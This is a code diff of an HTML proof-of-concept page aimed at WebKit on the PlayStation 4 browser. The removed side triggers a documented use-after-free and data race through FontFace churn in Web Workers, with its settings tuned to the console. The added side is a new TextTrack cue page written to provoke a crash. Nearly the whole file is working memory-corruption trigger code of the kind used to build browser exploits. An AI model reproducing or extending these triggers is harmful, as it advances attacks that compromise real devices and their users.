@@ -1,161 +1,53 @@
 <!DOCTYPE html>
-<!-- WebKit bug #317654 — CSSPrimitiveValue::customCSSText() race condition
-     Vectors: HashMap UAF (serializedPrimitiveValues) + bit-field data race (m_hasCachedCSSText)
-     Commit fix: 9619a6b973814eac7c3a2ec638150b98c62262f5
-     Affected: libSceNKWebKit.sprx / AppleWebKit/605.1.15 / Orbis OS -->
+<html>
+<body>
+<video id="v" controls muted width="640" height="480"></video>
 <pre id="log"></pre>
-<button id="btn">Run Test</button>
 <script>
-var NUM_WORKERS = 3;     // safe for PS4 — above 400 total objects triggers kernel panic
-var DURATION_MS = 1200;  // race window; original upstream test used 800ms
-var HANG_GRACE  = 650;   // extra ms before declaring hang
+function log(m) { document.getElementById('log').textContent += m + '\n'; }
 
-function log(msg) {
-    document.getElementById("log").textContent += msg + "\n";
+const v = document.getElementById('v');
+
+// Inserir cue GENÉRICO PRIMEIRO — antes de qualquer VTT
+// Isso garante que seja o primeiro filho do container de cues
+const genericTrack = v.addTextTrack('subtitles', 'Generic', 'pt');
+const frag = document.createDocumentFragment();
+const bg = document.createElement('span');
+bg.setAttribute('cuebackground', '');
+const cueEl = document.createElement('span');
+cueEl.setAttribute('cue', '');
+for (let i = 0; i < 10; i++) {
+    const s = document.createElement('span');
+    s.textContent = 'x';
+    cueEl.appendChild(s);
 }
+bg.appendChild(cueEl);
+frag.appendChild(bg);
 
-// GC helper — pressures FastMalloc via StringImpl churn and forces
-// CSSPrimitiveValue destructor calls, increasing remove() concurrency
-// on serializedPrimitiveValues() during the race window.
-// 2000 outer iterations = safe for PS4 (original used 10000, causes hang)
-function gc() {
-    function gcRec(n) {
-        if (n < 1)
-            return {};
-        var temp = { i: "ab" + i + (i / 100000) };
-        temp += "foo";
-        gcRec(n - 1);
+genericTrack.addCue(new TextTrackCue(0, 10, frag));
+genericTrack.mode = 'showing';
+log('generic track inserida PRIMEIRO');
+
+// Agora adiciona a VTT track (virá DEPOIS na render tree)
+const t = document.createElement('track');
+t.kind = 'subtitles';
+t.src = 'resources/cues.vtt';
+t.srclang = 'pt';
+t.default = true;
+v.appendChild(t);
+
+v.addEventListener('loadedmetadata', () => {
+    log('tracks=' + v.textTracks.length);
+    for (let i = 0; i < v.textTracks.length; i++) {
+        v.textTracks[i].mode = 'showing';
+        log('track[' + i + '] kind=' + v.textTracks[i].kind);
     }
-    for (var i = 0; i < 2000; i++)
-        gcRec(10);
-}
+    v.play().catch(e => log('play: ' + e));
+    log('aguardando crash...');
+});
 
-function buildWorkerSrc() {
-    return (
-        // gc() mirrored inside worker — forces destructor calls from worker thread
-        // amplifying concurrent remove() calls on the shared HashMap
-        "function gc() {" +
-            "function gcRec(n) {" +
-                "if (n < 1) return {};" +
-                "var temp = { i: 'ab' + i + (i / 100000) };" +
-                "temp += 'foo';" +
-                "gcRec(n - 1);" +
-            "}" +
-            "for (var i = 0; i < 2000; i++) gcRec(10);" +
-        "}" +
-
-        "function pump() {" +
-            "var dl = performance.now() + " + DURATION_MS + ";" +
-            "while (performance.now() < dl) {" +
-
-                // Vector 1 — HashMap UAF
-                // Fractional percentages produce unique CSSPrimitiveValues
-                // → map.add() on each FontFace; reassignment → map.remove()
-                // Concurrent add()/remove() triggers HashTable::rehash()
-                // rehash() frees backing buffer while another thread holds stale pointer
-                "var faces = [];" +
-                "for (var i = 0; i < 256; ++i) {" +
-                    "var frac = (i + 0.123456).toFixed(6) + '%';" +
-                    "var f = new FontFace('wk-' + i, 'url(x)', { sizeAdjust: frac });" +
-                    "f.sizeAdjust;" +
-                    "faces.push(f);" +
-                "}" +
-
-                // gc() after first batch — fires destructors → concurrent remove()
-                "gc();" +
-
-                // Reassign descriptors — triggers map.remove() + map.add() pairs
-                "for (var j = 0; j < faces.length; ++j) {" +
-                    "faces[j].sizeAdjust = (j + 0.654321).toFixed(6) + '%';" +
-                    "faces[j].sizeAdjust;" +
-                "}" +
-
-                // Vector 2 — bit-field race
-                // Integer percentages resolve to StaticCSSValuePool shared objects
-                // main thread writes m_hasCachedCSSText bit (read-modify-write)
-                // while worker reads m_primitiveUnitType from same unsigned word
-                "for (var k = 0; k < 256; ++k) {" +
-                    "var s = new FontFace('sh-' + k, 'url(x)', { sizeAdjust: k + '%' });" +
-                    "s.sizeAdjust; s.style; s.weight; s.width;" +
-                "}" +
-
-                // gc() after second batch — more destructor calls during active race window
-                "gc();" +
-            "}" +
-            "postMessage('done');" +
-        "}" +
-        "pump();"
-    );
-}
-
-function runTest() {
-    document.getElementById("btn").disabled = true;
-    document.getElementById("log").textContent = "";
-
-    var workersDone  = 0;
-    var workerStatus = [];
-    var hangTimer;
-
-    var blob   = new Blob([buildWorkerSrc()], { type: "text/javascript" });
-    var srcURL = URL.createObjectURL(blob);
-
-    log("PASS: starting " + NUM_WORKERS + " workers");
-
-    for (var i = 0; i < NUM_WORKERS; i++) {
-        workerStatus[i] = "running";
-        (function(idx) {
-            var w = new Worker(srcURL);
-            w.onmessage = function() {
-                workerStatus[idx] = "done";
-                workersDone++;
-                log("PASS: worker " + (idx + 1) + " finished");
-                if (workersDone === NUM_WORKERS) {
-                    clearTimeout(hangTimer);
-                    URL.revokeObjectURL(srcURL);
-                    log("PASS: all workers finished — race not triggered this run");
-                    document.getElementById("btn").disabled = false;
-                }
-            };
-        })(i);
-    }
-
-    // Main thread churn — concurrent with workers
-    // Accesses serializedPrimitiveValues() from main thread while workers do the same
-    // Also triggers m_hasCachedCSSText bit-field writes racing with worker reads
-    log("PASS: main thread churning for " + DURATION_MS + "ms");
-    var el = document.documentElement;
-    var dl = performance.now() + DURATION_MS;
-    while (performance.now() < dl) {
-        for (var i = 0; i < 256; ++i) {
-            el.style.width = (i + 0.7777).toFixed(6) + "%";
-            el.style.getPropertyValue("width");
-        }
-        gc();
-        el.style.height = "100%";
-        for (var i = 0; i < 64; ++i)
-            el.style.getPropertyValue("height");
-        gc();
-    }
-    el.style.width  = "";
-    el.style.height = "";
-    log("PASS: main thread churn done");
-
-    // Hang detection — if any worker fails to postMessage within grace period,
-    // the HashTable probe loop is cycling on corrupted table state (UAF active)
-    hangTimer = setTimeout(function() {
-        var hung = 0;
-        for (var i = 0; i < NUM_WORKERS; i++) {
-            if (workerStatus[i] === "running") {
-                hung++;
-                log("FAIL: worker " + (i + 1) + " did not respond — HashMap corrupted");
-            }
-        }
-        if (hung > 0)
-            log("FAIL: race triggered — " + hung + " worker(s) in infinite probe loop (UAF)");
-        URL.revokeObjectURL(srcURL);
-        document.getElementById("btn").disabled = false;
-    }, DURATION_MS + HANG_GRACE);
-}
-
-document.getElementById("btn").onclick = function() { runTest(); };
+v.addEventListener('error', e => log('VIDEO ERRO: ' + v.error.code));
+v.src = 'resurcces/test.mp4';
 </script>
+</body>
+</html>
